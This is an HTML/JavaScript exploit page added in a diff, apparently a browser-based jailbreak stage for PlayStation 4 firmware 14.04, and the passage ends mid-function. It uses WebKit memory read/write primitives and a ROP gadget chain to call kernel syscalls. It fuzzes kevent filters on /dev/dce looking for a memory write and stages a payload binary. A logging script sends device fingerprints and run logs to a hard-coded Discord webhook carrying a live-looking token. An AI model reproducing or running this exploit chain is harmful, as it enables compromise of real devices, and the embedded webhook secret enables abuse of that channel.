@@ -1,0 +1,861 @@
+<!doctype html>
+<html lang="en">
+<head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-store, max-age=0">
+<meta name="color-scheme" content="dark">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Private SploitHEN Weby · 14.04 · b10</title>
+<style>
+ *{box-sizing:border-box}
+ html,body{margin:0;height:100%;background:#0b0c0e;color:#c6ccd5;
+   font:13px/1.6 ui-monospace,SFMono-Regular,"SF Mono",Menlo,Consolas,"Courier New",monospace;
+   -webkit-font-smoothing:antialiased}
+ body{display:flex;flex-direction:column;overflow:hidden}
+ header{flex:0 0 auto;display:flex;align-items:baseline;gap:14px;
+   padding:16px 22px 13px;background:#0e1013;border-bottom:1px solid #1d2128}
+ .mark{color:#eef2f7;font-size:11.5px;letter-spacing:.28em;text-transform:uppercase}
+ .sub{color:#6b7380;font-size:11.5px}
+ #state{margin-left:auto;color:#8a94a2;font-size:11.5px;letter-spacing:.05em}
+ main{flex:1 1 auto;min-height:0;overflow:auto;padding:20px 22px 28px;background:#0b0c0e}
+ #log{margin:0;white-space:pre-wrap;word-break:break-word;color:#aeb6c2;
+   font-size:16px;line-height:1.72}
+ footer{flex:0 0 auto;display:flex;align-items:baseline;
+   padding:11px 22px;background:#0e1013;border-top:1px solid #1d2128;
+   color:#6f7885;font-size:12px}
+ #foot{flex:1 1 auto}
+ .bad{color:#d06060}
+ ::selection{background:#e8edf4;color:#0b0c0e}
+</style>
+</head>
+<body>
+
+<header>
+  <span class="mark">Private SploitHEN Weby</span>
+  <span class="sub">14.04 · stage b10 · dce lane</span>
+  <span id="state">boot</span>
+</header>
+
+<main id="scroll"><pre id="log"></pre></main>
+
+<footer>
+  <span id="foot">waiting</span>
+</footer>
+
+<script>
+/* Flight recorder. Runs before the stage module and keeps the whole process:
+   every mark, every error, the recon bundle, and one file at the end.
+
+   The log is also mirrored into localStorage while it runs, so a run that
+   panics the console (no pagehide, no upload) is still shipped by the next
+   visit - it arrives at the top of that run's file. One file per console per
+   page still holds: the dead run is a section, not a second message. */
+window.GJ = (function () {
+  var URL_ = 'https://discord.com/api/webhooks/1578463394648825996/FyNtxh0GrK8Amz9sJOlkreg3T0TuKdHd18NAPTbKV89eu5q46EMCsnKIYGuBD9Xqs88q';
+  var STORE = 'gj1404.pending.v1';
+  var NL = String.fromCharCode(10);
+  var L = [], SENT = false, FINISHED = false, STARTED = false;
+  var PHASE = 'boot', VERDICT = 'running', PREV = '', PREV_T = 0, RECON = null;
+  var el = null, stateEl = null, footEl = null, scrollEl = null;
+  var renderTimer = 0, persistTimer = 0, lastPersist = 0;
+
+  /* a run that never uploaded becomes this run's first section */
+  try {
+    var raw = localStorage.getItem(STORE);
+    if (raw) {
+      var o = JSON.parse(raw);
+      if (o && o.text && o.t && (Date.now() - o.t) < 86400000) {
+        PREV = String(o.text).slice(0, 1800000);
+        PREV_T = o.t;
+      } else localStorage.removeItem(STORE);
+    }
+  } catch (e) {}
+
+  function nowISO() { return new Date().toISOString(); }
+  function kb(n) { return Math.round(n / 1024); }
+
+  function bind() {
+    el = document.getElementById('log');
+    stateEl = document.getElementById('state');
+    footEl = document.getElementById('foot');
+    scrollEl = document.getElementById('scroll');
+  }
+
+  function render() {
+    renderTimer = 0;
+    if (!el) bind();
+    if (!el) return;
+    el.textContent = L.slice(-420).join(NL);
+    if (scrollEl) scrollEl.scrollTop = scrollEl.scrollHeight;
+    if (stateEl && !FINISHED) stateEl.textContent = PHASE;
+  }
+
+  function scheduleRender() {
+    if (!renderTimer) renderTimer = setTimeout(render, 90);
+  }
+
+  function persist() {
+    persistTimer = 0;
+    if (Date.now() - lastPersist < 400) {
+      if (!persistTimer) persistTimer = setTimeout(persist, 400);
+      return;
+    }
+    lastPersist = Date.now();
+    try {
+      localStorage.setItem(STORE, JSON.stringify({ t: Date.now(), text: L.join(NL) }));
+    } catch (e) {}
+  }
+
+  function schedulePersist() {
+    if (!persistTimer) persistTimer = setTimeout(persist, 400);
+  }
+
+  function mark(tag, detail) {
+    var d = detail == null ? '' : String(detail).replace(/\s+/g, ' ');
+    if (d.length > 360) d = d.slice(0, 360) + '…';
+    L.push((tag + '            ').slice(0, 12) + (d ? '  ' + d : ''));
+    if (L.length > 6000) L.splice(0, L.length - 6000);
+    scheduleRender();
+    schedulePersist();
+  }
+
+  function glInfo() {
+    try {
+      var c = document.createElement('canvas');
+      var g = c.getContext('webgl') || c.getContext('experimental-webgl');
+      if (!g) return null;
+      var d = g.getExtension('WEBGL_debug_renderer_info');
+      return {
+        vendor: g.getParameter(g.VENDOR),
+        renderer: g.getParameter(g.RENDERER),
+        unmasked: d ? g.getParameter(d.UNMASKED_RENDERER_WEBGL) : null,
+        version: g.getParameter(g.VERSION)
+      };
+    } catch (e) { return { error: String(e) }; }
+  }
+
+  function recon() {
+    var f = {};
+    try { f['2d'] = !!document.createElement('canvas').getContext('2d'); } catch (e) { f['2d'] = 'throw'; }
+    try { f.bmp = !!document.createElement('canvas').getContext('bitmaprenderer'); } catch (e) { f.bmp = 'throw'; }
+    try { f.webgl = !!glInfo(); } catch (e) { f.webgl = 'throw'; }
+    f.wasm = typeof WebAssembly === 'object';
+    f.sab = typeof SharedArrayBuffer === 'function';
+    f.fontface = !!window.FontFace;
+    f.createib = !!window.createImageBitmap;
+    f.streams = typeof ReadableStream === 'function';
+    f.offscreen = typeof OffscreenCanvas === 'function';
+    f.rab = typeof ResizeObserver === 'function';
+    RECON = {
+      when: nowISO(), href: location.href, ua: navigator.userAgent,
+      platform: navigator.platform, language: navigator.language,
+      cores: navigator.hardwareConcurrency || null,
+      memory: (performance && performance.memory) ? {
+        used: performance.memory.usedJSHeapSize,
+        limit: performance.memory.jsHeapSizeLimit
+      } : null,
+      screen: { w: screen.width, h: screen.height, dpr: devicePixelRatio },
+      viewport: { w: innerWidth, h: innerHeight },
+      feats: f, gl: glInfo()
+    };
+    mark('recon', '2d=' + f['2d'] + ' bmp=' + f.bmp + ' webgl=' + f.webgl +
+                  ' wasm=' + f.wasm + ' sab=' + f.sab + ' fontface=' + f.fontface);
+  }
+
+  function body(reason) {
+    var out = [
+      'private sploithen weby 14.04 - one-shot stage b10 (dce lane)',
+      'verdict  : ' + VERDICT,
+      'reason   : ' + (reason || ''),
+      'phase    : ' + PHASE,
+      'when     : ' + nowISO(),
+      'href     : ' + location.href,
+      'ua       : ' + navigator.userAgent,
+      'platform : ' + navigator.platform + ' cores=' + (navigator.hardwareConcurrency || '?'),
+      'screen   : ' + screen.width + 'x' + screen.height + ' dpr=' + devicePixelRatio,
+      'started  : ' + (STARTED ? 'yes' : 'no'),
+      'lines    : ' + L.length,
+      'previous : ' + (PREV ? ('recovered, ' + PREV.split(NL).length + ' lines @ ' + new Date(PREV_T).toISOString()) : 'none'),
+      '',
+      '== recon ' + new Array(56).join('='),
+      JSON.stringify(RECON || {}, null, 1),
+      ''
+    ];
+    if (PREV) out.push('== previous run (never uploaded) ' + new Array(33).join('='), PREV, '');
+    out.push('== full trace ' + new Array(52).join('='), L.join(NL), '');
+    return out.join(NL);
+  }
+
+  function clearPending() {
+    try { localStorage.removeItem(STORE); } catch (e) {}
+  }
+
+  function ship(reason, sync) {
+    if (SENT) return;
+    SENT = true;
+    /* a PC opening the site must not post into the console channel */
+    if (!/PlayStation/i.test(navigator.userAgent || '')) {
+      mark('ship', 'skipped - not a console user agent');
+      return;
+    }
+    var text = body(reason);
+    var summary = 'private sploithen weby 14.04 b10 · ' + VERDICT + ' · ' + (reason || '') +
+                  ' · ' + L.length + ' lines · ' + kb(text.length) + ' KB';
+    try {
+      var fd = new FormData();
+      fd.append('payload_json', JSON.stringify({ content: '```' + NL + summary + NL + '```' }));
+      var blob = new Blob([text], { type: 'text/plain' });
+      try { fd.append('file', blob, 'private-sploithen-weby-1404-b10-' + Date.now() + '.txt'); }
+      catch (e) { fd.append('file', blob); }
+      var x = new XMLHttpRequest();
+      x.open('POST', URL_, !sync);
+      if (sync) {
+        x.send(fd);
+        if (x.status === 200 || x.status === 204) clearPending();
+      } else {
+        x.timeout = 30000;
+        x.onload = function () {
+          if (x.status === 200 || x.status === 204) clearPending();
+          else SENT = false;
+        };
+        x.onerror = function () { SENT = false; };
+        x.ontimeout = function () { SENT = false; };
+        x.send(fd);
+      }
+    } catch (e) {
+      SENT = false;
+      mark('ship', 'failed: ' + e);
+    }
+  }
+
+  function finish(reason, verdict, last) {
+    if (verdict) VERDICT = verdict;
+    if (last) {
+      FINISHED = true;
+      PHASE = 'done';
+      mark('verdict', VERDICT + (reason ? ' - ' + reason : ''));
+      if (stateEl) {
+        stateEl.textContent = VERDICT;
+        stateEl.className = /ERROR|FAIL|WRONG|NO-|INCOMPLETE/.test(VERDICT) ? 'bad' : '';
+      }
+      if (footEl) footEl.textContent = VERDICT + (reason ? ' · ' + reason : '');
+      ship(reason, false);
+    } else {
+      mark('verdict?', VERDICT + (reason ? ' - ' + reason : ''));
+    }
+  }
+
+  function fatal(e) {
+    var s = e && e.stack ? String(e.stack) : String(e);
+    mark('fatal', s.split(NL)[0]);
+    if (s.indexOf(NL) >= 0) mark('stack', s.split(NL).slice(1, 4).join(' | ').slice(0, 600));
+    finish('fatal', 'ERROR', true);
+  }
+
+  window.onerror = function (msg, src, line, col) {
+    mark('js-error', msg + ' @' + line + ':' + col);
+    if (!STARTED && !FINISHED) fatal('stage never started: ' + msg);
+    return false;
+  };
+  window.addEventListener('unhandledrejection', function (e) {
+    var r = e && e.reason;
+    mark('rejection', (r && r.message) || String(r));
+  });
+  window.addEventListener('pagehide', function () {
+    if (!SENT) {
+      if (!FINISHED) { FINISHED = true; VERDICT = 'CLOSED'; mark('pagehide', 'page closed before finish'); }
+      ship('page closed', true);
+    }
+  });
+
+  /* if the module never starts, say so in a file instead of a blank page */
+  setTimeout(function () {
+    if (!STARTED && !FINISHED) fatal('stage module never started');
+  }, 20000);
+
+  bind();
+  mark('boot', 'private sploithen weby 14.04 · stage b10 · dce lane');
+  mark('note', 'a bad filter cell can panic the kernel; cold boot if it freezes');
+  recon();
+
+  return {
+    mark: mark,
+    recon: recon,
+    started: function () { STARTED = true; mark('boot', 'stage module started'); },
+    setPhase: function (p) { PHASE = p; if (stateEl) stateEl.textContent = p; },
+    finish: finish,
+    fatal: fatal,
+    alive: function () { return !FINISHED; },
+    watchdog: function (ms) {
+      setTimeout(function () {
+        if (!FINISHED) {
+          mark('watchdog', 'stalled in phase ' + PHASE);
+          finish('watchdog after ' + Math.round(ms / 1000) + 's', 'INCOMPLETE', true);
+        }
+      }, ms);
+    }
+  };
+})();
+</script>
+
+<script type="module" onerror="GJ.fatal('stage module failed to load (404 on lib/? that is the whole run)')">
+import { establishPrimitive } from './lib/core.js';
+import { installWindowP, pairStatus } from './lib/mem.js';
+import { int64 } from './lib/int64.js';
+import { PS4 } from './lib/ps4_offsets.js';
+
+/* 14.04 stage, build 10. One page, one pass, one file.
+
+   The canvas/bitmaprenderer construction is gone - on this build it produces
+   a detached context, not a freed one, so there is nothing to groom. What
+   replaces it is the lane the log already proved reachable:
+
+     WebKit r/w (proven on 14.04) -> libkernel syscall stubs -> syscalls
+     -> open("/dev/dce") -> kqueue -> kevent filter sweep -47..-11
+
+   Every 14.04 kernel offset that does not exist is not needed: the dce
+   filters are reached with syscall numbers from the ABI, not with kernel
+   RVAs. That is the whole point of the lane. The stage stops at a proven
+   filter set or a proven user-memory write; it does not claim a jailbreak
+   it did not get.
+
+   Offsets: the 14.04 WebKit is the 14.02/13.52 module (15/15 gadgets is in
+   the log). Every gadget is re-checked here before it is used, and libkernel
+   is re-aligned to a 0x4000 boundary and re-scanned for stubs. A mismatch
+   stops the run instead of writing into the wrong place. */
+
+const OFF = PS4['14.02'];
+const SYS = { open: 5, close: 6, kqueue: 362, kevent: 363, getuid: 24 };
+
+const EV_ADD = 0x0001, EV_DELETE = 0x0002, EV_ENABLE = 0x0004;
+const EV_ONESHOT = 0x0010, EV_CLEAR = 0x0020;
+const NOTE_TRIGGER = 0x01000000, EVFILT_USER = -11, EVFILT_TIMER = -7;
+const O_RDWR = 2;
+
+const keep = [];
+let P = null;
+let mainMf = null, mainOrig = null, armed = false;
+let dce = -1, kq = -1, lastErrno = 0, ctlOk = false;
+
+function tick() { return new Promise(function (r) { setTimeout(r, 0); }); }
+function stop(msg, verdict) { throw { stageStop: true, message: msg, verdict: verdict || 'ERROR' }; }
+
+/* ---- bases, gadgets, stubs ------------------------------------------- */
+
+function resolveBases() {
+  const cell = P.leakval(Math.expm1);
+  const fnCell = P.read8(cell.add32(0x18));
+  const fn = P.read8(fnCell.add32(OFF.wk_JSFunction_m_function));
+  let wk = fn.sub32(OFF.wk_expm1_builtin);
+
+  GJ.mark('base', 'webkit raw=' + wk + ' rva=0x' + OFF.wk_expm1_builtin.toString(16));
+  if (!(wk.hi > 0)) stop('webkit base did not resolve', 'NO-BASE');
+
+  const errFn = P.read8(wk.add32(OFF.wk___imp___error));
+  let libk = errFn.sub32(OFF.k__error);
+  const adj = libk.low & 0x3fff;
+  if (adj) {
+    libk = libk.sub32(adj);
+    GJ.mark('base', 'libkernel adjust=0x' + adj.toString(16) + ' base=' + libk);
+  }
+  if (!(libk.hi > 0)) stop('libkernel base did not resolve', 'NO-BASE');
+  return { wk: wk, libk: libk, errFn: errFn, cell: cell };
+}
+
+const GADGETS = [
+  ['POP_RDI_RET', 'wk_POP_RDI_RET', [0x5f, 0xc3]],
+  ['POP_RSI_RET', 'wk_POP_RSI_RET', [0x5e, 0xc3]],
+  ['POP_RDX_RET', 'wk_POP_RDX_RET', [0x5a, 0xc3]],
+  ['POP_RCX_RET', 'wk_POP_RCX_RET', [0x59, 0xc3]],
+  ['POP_R8_RET', 'wk_POP_R8_RET', [null, 0x58, 0xc3]],
+  ['POP_R9_RET', 'wk_POP_R9_RET', [null, 0x59, 0xc3]],
+  ['POP_RAX_RET', 'wk_POP_RAX_RET', [0x58, 0xc3]],
+  ['LEAVE_RET', 'wk_LEAVE_RET', [0xc9, 0xc3]],
+  ['MOV_RDI_RAX_RET', 'wk_MOV_QWORD_PTR_RDI_RAX_RET', [0x48, 0x89, 0x07, 0xc3]],
+  ['G0', 'wk_MOV_RDI_RSI_30_CALL', [0x48, 0x8b, 0x7e, 0x30]],
+  ['G1', 'wk_POP_RAX_MOV_RAX_JMP_18', [0x58, 0x48, 0x8b, 0x07]],
+  ['G2', 'wk_PUSH_RBP_MOV_RBP_RSP_10', [0x55, 0x48, 0x89, 0xe5]],
+  ['G3', 'wk_MOV_RDI_RAX_8_CALL_20', [0x48, 0x8b, 0x78, 0x08]],
+  ['G4', 'wk_MOV_RDX_RAX_18_CALL_10', [0x48, 0x8b, 0x50, OFF.pivot_view_sp]],
+  ['G5', 'wk_PUSH_RDX_POP_RSP_RET', [0x52, 0x5c, 0xc3]]
+];
+
+function verifyGadgets(wk) {
+  const G = {};
+  const bad = [];
+  for (const [name, key, pat] of GADGETS) {
+    const rva = OFF[key];
+    if (rva === undefined) { bad.push(name + ':no-rva'); continue; }
+    const a = wk.add32(rva);
+    let good = true;
+    for (let i = 0; i < pat.length; ++i) {
+      if (pat[i] === null) continue;
+      if (P.read1(a.add32(i)) !== (pat[i] & 0xff)) { good = false; break; }
+    }
+    if (good) G[name] = a;
+    else bad.push(name + '@0x' + rva.toString(16));
+  }
+  if (bad.length) stop('gadget table does not fit this WebKit: ' + bad.join(','), 'GADGET-MISMATCH');
+  return G;
+}
+
+function scanStubs(libk) {
+  const want = new Set(Object.keys(SYS).map(function (k) { return SYS[k]; }));
+  const map = new Map();
+  const limits = [OFF.k_scan_stage2 || 0x60000, 0x100000];
+  for (let s = 0; s < limits.length && want.size; ++s) {
+    for (let o = 0; o < limits[s] && want.size; o += 16) {
+      const v = P.read8(libk.add32(o));
+      if ((v.low & 0x00ffffff) !== 0xc0c748 || (v.hi >>> 24) !== 0x49) continue;
+      const num = ((v.low >>> 24) | ((v.hi & 0x00ffffff) << 8)) >>> 0;
+      if (!want.has(num)) continue;
+      map.set(num, libk.add32(o));
+      want.delete(num);
+    }
+  }
+  if (want.size) stop('libkernel syscall stubs missing: ' + Array.from(want).join(','), 'NO-STUBS');
+  GJ.mark('stubs', 'resolved ' + map.size + '/' + Object.keys(SYS).length);
+  return map;
+}
+
+/* ---- ROP bridge (the proven 14.00 caller, unchanged in shape) --------- */
+
+function buildBridge(B, G, stubs) {
+  const JSVALUE_UNDEFINED = new int64(0x0a, 0xfffffff7);
+  const argGadget = [G.POP_RDI_RET, G.POP_RSI_RET, G.POP_RDX_RET,
+                     G.POP_RCX_RET, G.POP_R8_RET, G.POP_R9_RET];
+
+  function bufAddr(ab) {
+    const c = P.leakval(ab);
+    return P.read8(P.read8(c.add32(OFF.wk_ArrayBuffer_m_impl))
+                     .add32(OFF.wk_ArrayBuffer_m_contents_m_data));
+  }
+  function put(dv, at, v) {
+    if (typeof v === 'number') {
+      dv.setUint32(at, v >>> 0, true);
+      dv.setUint32(at + 4, v < 0 ? 0xffffffff : 0, true);
+    } else {
+      dv.setUint32(at, v.low >>> 0, true);
+      dv.setUint32(at + 4, v.hi >>> 0, true);
+    }
+  }
+
+  const PB = Math.max(0x28, (OFF.pivot_view_sp + 8 + 0xf) & ~0xf);
+  const sb = new ArrayBuffer(0x20), pb = new ArrayBuffer(PB);
+  const kb = new ArrayBuffer(0x2000), fb = new ArrayBuffer(0x40);
+  keep.push(sb, pb, kb, fb);
+  const ctx = {
+    storeDv: new DataView(sb), pivotDv: new DataView(pb),
+    stackDv: new DataView(kb), frameDv: new DataView(fb),
+    stackU8: new Uint8Array(kb), frameU8: new Uint8Array(fb)
+  };
+  keep.push(ctx.storeDv, ctx.pivotDv, ctx.stackDv, ctx.frameDv, ctx.stackU8, ctx.frameU8);
+  ctx.S = bufAddr(sb); ctx.P = bufAddr(pb); ctx.K = bufAddr(kb); ctx.F = bufAddr(fb);
+  put(ctx.storeDv, 0x00, G.G1); put(ctx.storeDv, 0x08, ctx.P);
+  put(ctx.storeDv, 0x10, G.G3); put(ctx.storeDv, 0x18, G.G2);
+  put(ctx.pivotDv, 0x00, ctx.P); put(ctx.pivotDv, 0x10, G.G5);
+  put(ctx.pivotDv, 0x20, G.G4);
+
+  mainMf = P.read8(B.cell.add32(0x18)).add32(OFF.wk_JSFunction_m_function);
+  mainOrig = P.read8(mainMf);
+  const pivotObj = {};
+  keep.push(pivotObj);
+  const pivotCell = P.leakval(pivotObj);
+  P.write8(mainMf, G.G0);
+  armed = true;
+
+  function trigger() {
+    const saved = P.read8(pivotCell);
+    P.write8(pivotCell, ctx.S);
+    Math.expm1(pivotObj);
+    P.write8(pivotCell, saved);
+    return {
+      lo: ctx.frameDv.getUint32(0, true),
+      hi: ctx.frameDv.getUint32(4, true),
+      i32: ctx.frameDv.getUint32(0, true) | 0
+    };
+  }
+
+  function callAddr(target, args) {
+    ctx.stackU8.fill(0); ctx.frameU8.fill(0);
+    const insts = [];
+    for (let i = 0; i < args.length; ++i) { insts.push(argGadget[i]); insts.push(args[i]); }
+    const targetIdx = insts.length;
+    insts.push(target);
+    insts.push(G.POP_RDI_RET); insts.push(ctx.F);
+    insts.push(G.MOV_RDI_RAX_RET);
+    insts.push(G.POP_RAX_RET); insts.push(JSVALUE_UNDEFINED);
+    insts.push(G.LEAVE_RET);
+    let at = 0x2000 - 8 * insts.length;
+    if (((ctx.K.low + at + 8 * targetIdx) & 0xf) !== 0) at -= 8;
+    for (let i = 0; i < insts.length; ++i) put(ctx.stackDv, at + 8 * i, insts[i]);
+    put(ctx.pivotDv, OFF.pivot_view_sp, ctx.K.add32(at));
+    return trigger();
+  }
+
+  const call = function (num) {
+    const a = [];
+    for (let i = 1; i < arguments.length; ++i) a.push(arguments[i]);
+    const target = stubs.get(num);
+    if (!target) stop('syscall ' + num + ' not in stub table', 'NO-STUB');
+    return callAddr(target, a);
+  };
+
+  function errno() {
+    const r = callAddr(B.errFn, []);
+    const a = new int64(r.lo, r.hi);
+    return (a.hi === 0 && a.low === 0) ? -1 : (P.read4(a) | 0);
+  }
+
+  return { bufAddr: bufAddr, call: call, errno: errno };
+}
+
+/* ---- dce lane --------------------------------------------------------- */
+
+function cstr(s) {
+  const b = new ArrayBuffer(s.length + 1);
+  const u = new Uint8Array(b);
+  for (let i = 0; i < s.length; ++i) u[i] = s.charCodeAt(i) & 0xff;
+  u[s.length] = 0;
+  keep.push(b, u);
+  return BR.bufAddr(b);
+}
+
+let BR = null;
+let evDv = null, outDv = null, tsDv = null, evAddr = 0, outAddr = 0, tsAddr = 0;
+
+function hex64(dv, off) {
+  const lo = dv.getUint32(off, true) >>> 0;
+  const hi = dv.getUint32(off + 4, true) >>> 0;
+  return '0x' + hi.toString(16) + ('00000000' + lo.toString(16)).slice(-8);
+}
+
+function put64(dv, off, v) {
+  if (typeof v === 'number') {
+    dv.setUint32(off, v >>> 0, true);
+    dv.setUint32(off + 4, v < 0 ? 0xffffffff : 0, true);
+  } else {
+    dv.setUint32(off, v.low >>> 0, true);
+    dv.setUint32(off + 4, v.hi >>> 0, true);
+  }
+}
+
+function evSet(ident, filter, flags, fflags, data) {
+  put64(evDv, 0, ident);
+  evDv.setInt16(8, filter, true);
+  evDv.setUint16(10, flags, true);
+  evDv.setUint32(12, fflags >>> 0, true);
+  put64(evDv, 16, data);
+  put64(evDv, 24, 0);
+}
+
+function kv(args) {
+  const r = BR.call.apply(null, [SYS.kevent].concat(args)).i32;
+  const e = r < 0 ? BR.errno() : 0;
+  lastErrno = e;
+  return { rv: r, err: e };
+}
+function change(id, flags, fflags, data) {
+  evSet(dce, id, flags, fflags, data);
+  return kv([kq, evAddr, 1, 0, 0, 0]);
+}
+function poll(ms) {
+  put64(tsDv, 0, Math.floor((ms || 0) / 1000));
+  put64(tsDv, 8, ((ms || 0) % 1000) * 1e6);
+  outDv.setUint32(0, 0, true);
+  return kv([kq, 0, 0, outAddr, 1, tsAddr]);
+}
+function eventText() {
+  return 'ident=' + hex64(outDv, 0) +
+         ' filter=' + outDv.getInt16(8, true) +
+         ' flags=0x' + outDv.getUint16(10, true).toString(16) +
+         ' fflags=0x' + outDv.getUint32(12, true).toString(16) +
+         ' data=' + hex64(outDv, 16) +
+         ' udata=' + hex64(outDv, 24);
+}
+
+async function control() {
+  /* EVFILT_TIMER is self-triggering: no fd and no borrowed device filter, so it
+     proves struct layout + kevent delivery on its own. The old control used
+     EVFILT_USER=-10 (macOS); FreeBSD/PS4 has it at -11, so it registered LIO
+     and then waited for a trigger that could never arrive. */
+  evSet(1, EVFILT_TIMER, EV_ADD | EV_ONESHOT, 0, 20);
+  let r = kv([kq, evAddr, 1, 0, 0, 0]);
+  GJ.mark('ctl', 'timer add rc=' + r.rv + ' errno=' + r.err);
+  if (r.rv !== 0) return false;
+  const p = poll(300);
+  GJ.mark('ctl', 'timer poll rc=' + p.rv + ' errno=' + p.err + (p.rv > 0 ? ' ' + eventText() : ''));
+  evSet(1, EVFILT_TIMER, EV_DELETE, 0, 0);
+  kv([kq, evAddr, 1, 0, 0, 0]);
+  return p.rv === 1 && outDv.getInt16(8, true) === EVFILT_TIMER;
+}
+
+async function pass1() {
+  const accepted = [];
+  GJ.setPhase('scan -47..-12');
+  /* -11 is EVFILT_USER, a built-in. A vendor filter below it is the lane. */
+  for (let id = -47; id <= -12; ++id) {
+    const r = change(id, EV_ADD, 0, 0);
+    GJ.mark('fid', 'id=' + id + ' rc=' + r.rv + ' errno=' + r.err);
+    if (r.rv === 0) accepted.push(id);
+    if ((id & 3) === 0) await tick();
+  }
+  GJ.mark('accepted', accepted.length ? accepted.join(',') : 'none');
+  return accepted;
+}
+
+async function pass2(accepted) {
+  GJ.setPhase('enable/delete');
+  for (const id of accepted) {
+    let r = change(id, EV_ENABLE, 0, 0);
+    GJ.mark('pass2', 'id=' + id + ' enable rc=' + r.rv + ' errno=' + r.err);
+    r = change(id, EV_DELETE, 0, 0);
+    GJ.mark('pass2', 'id=' + id + ' delete rc=' + r.rv + ' errno=' + r.err);
+    await tick();
+  }
+}
+
+async function pass3(accepted) {
+  GJ.setPhase('fflags/data matrix');
+  const FFLAGS = [0, 1, 0x10, 0x100, 0xffffffff];
+  const DATA = [0, 1, 0x100, 0x1000, -1];
+  let logged = 0;
+  for (const id of accepted) {
+    for (const ff of FFLAGS) {
+      for (const d of DATA) {
+        const r = change(id, EV_ADD | EV_ONESHOT, ff, d);
+        if (r.rv === 0 || r.err !== 22) {
+          GJ.mark('matrix', 'id=' + id + ' ff=0x' + ff.toString(16) +
+                            ' data=' + d + ' rc=' + r.rv + ' errno=' + r.err);
+          logged++;
+        }
+        if (r.rv === 0) change(id, EV_DELETE, 0, 0);
+      }
+      await tick();
+    }
+  }
+  GJ.mark('matrix', logged + ' non-EINVAL cells');
+}
+
+const CANARY = 0xc0de4e01;
+
+async function pass4(accepted, canAddr, canDv) {
+  GJ.setPhase('trigger/canary');
+  let hit = -1;
+      for (const id of accepted) {
+    for (const ff of [0, 1, 0x10, 0x100, 0xffffffff]) {
+      for (let i = 0; i < 0x1000; i += 4) canDv.setUint32(i, CANARY, true);
+      evSet(dce, id, EV_ADD | EV_ONESHOT, ff, canAddr);
+      let r = kv([kq, evAddr, 1, 0, 0, 0]);
+      GJ.mark('trig', 'id=' + id + ' ff=0x' + ff.toString(16) + ' add rc=' + r.rv + ' errno=' + r.err);
+      if (r.rv !== 0) continue;
+      for (let n = 0; n < 3; ++n) {
+        const p = poll();
+        if (p.rv > 0) GJ.mark('trig', 'id=' + id + ' ev ' + eventText());
+        await tick();
+      }
+      let at = -1;
+      for (let i = 0; i < 0x1000; i += 4) {
+        if (canDv.getUint32(i, true) !== CANARY) { at = i; break; }
+      }
+      if (at >= 0) {
+        GJ.mark('canary', 'id=' + id + ' ff=0x' + ff.toString(16) + ' changed +0x' +
+                          at.toString(16) + ' = 0x' + canDv.getUint32(at, true).toString(16));
+        if (hit < 0) hit = at;
+      }
+      change(id, EV_DELETE, 0, 0);
+      await tick();
+    }
+  }
+  return hit;
+}
+
+/* ---- payload ---------------------------------------------------------- */
+
+/* Load the served container into the page and prove it before anything fires.
+   This is the whole payload side that can be checked from userland: entry
+   byte, size word, zlib header, sha256. A mispacked image fails HERE and says
+   which field is wrong, instead of hanging in the loader with no log. The
+   kernel half of the load still needs a kernel write; that is the lane below. */
+async function stagePayload() {
+  GJ.setPhase('payload');
+  let meta = null, src = 'none';
+  try {
+    const r = await fetch('../../payload.json', { cache: 'no-store' });
+    if (r.ok) { meta = await r.json(); src = 'payload.json'; }
+  } catch (e) {}
+  if (!meta) {
+    try {
+      const r = await fetch('../../api/status', { cache: 'no-store' });
+      if (r.ok) {
+        const j = await r.json();
+        if (j && j.payload && j.payload.exists) { meta = j.payload; src = 'api/status'; }
+      }
+    } catch (e) {}
+  }
+
+  let buf = null;
+  try {
+    const r = await fetch('../../payload.bin', { cache: 'no-store' });
+    if (!r.ok) { GJ.mark('payload', 'fetch ' + r.status); return { ok: false, detail: 'fetch ' + r.status }; }
+    buf = await r.arrayBuffer();
+  } catch (e) {
+    GJ.mark('payload', 'fetch failed: ' + e);
+    return { ok: false, detail: 'fetch failed' };
+  }
+
+  const u8 = new Uint8Array(buf), dv = new DataView(buf);
+  const out = [buf.byteLength + ' B'];
+  let ok = true;
+
+  if (u8[0] !== 0xe9) { ok = false; out.push('entry=0x' + (u8[0] || 0).toString(16) + ' not e9'); }
+  if (meta && meta.size && meta.size !== buf.byteLength) {
+    ok = false; out.push('size ' + buf.byteLength + ' != meta ' + meta.size);
+  }
+  if (meta && meta.layout) {
+    const l = meta.layout;
+    if (l.size_off + 4 <= buf.byteLength) {
+      const sw = dv.getUint32(l.size_off, true);
+      if (sw !== l.stream_len) { ok = false; out.push('size-word ' + sw + ' != ' + l.stream_len); }
+      else out.push('size-word ok');
+    }
+    if (l.blob_off + 2 <= buf.byteLength) {
+      const cmf = u8[l.blob_off], flg = u8[l.blob_off + 1];
+      const zok = (cmf & 0x0f) === 8 && (((cmf << 8) + flg) % 31) === 0;
+      if (!zok) { ok = false; out.push('zlib ' + cmf.toString(16) + flg.toString(16) + ' bad'); }
+      else out.push('zlib ' + cmf.toString(16) + flg.toString(16));
+    }
+    out.push('blob=0x' + l.blob_off.toString(16) + ' size_off=0x' + l.size_off.toString(16));
+  } else out.push('layout=none');
+
+  let sha = null;
+  try {
+    if (window.crypto && crypto.subtle && crypto.subtle.digest) {
+      const d = await crypto.subtle.digest('SHA-256', buf);
+      sha = Array.prototype.map.call(new Uint8Array(d), function (b) {
+        return ('0' + b.toString(16)).slice(-2);
+      }).join('');
+      out.push('sha ' + sha.slice(0, 16));
+      if (meta && meta.sha256 && sha !== meta.sha256) { ok = false; out.push('sha MISMATCH'); }
+    } else out.push('sha n/a');
+  } catch (e) { out.push('sha err'); }
+
+  GJ.mark('payload', (ok ? 'ok · ' : 'BAD · ') + out.join(' · ') + ' · meta=' + src);
+  keep.push(buf);
+  return { ok: ok, meta: meta, bytes: buf.byteLength, sha: sha };
+}
+
+/* ---- run -------------------------------------------------------------- */
+
+(async function main() {
+  let outcome = null;
+  try {
+    GJ.started();
+    GJ.watchdog(150000);
+
+    const ua = navigator.userAgent || '';
+    const m = /PlayStation\s+4[\/ ](\d+)\.(\d+)/.exec(ua);
+    const fw = m ? (+m[1]) * 100 + (+m[2]) : 0;
+    GJ.mark('fw', 'parsed=' + (fw || 'none'));
+    if (fw !== 1404) stop('firmware ' + (fw || 'unknown') + ' is not 14.04', 'WRONG-FW');
+
+    const pl = await stagePayload();
+    if (!GJ.alive()) return;
+    if (location.search.indexOf('stop=payload') >= 0) {
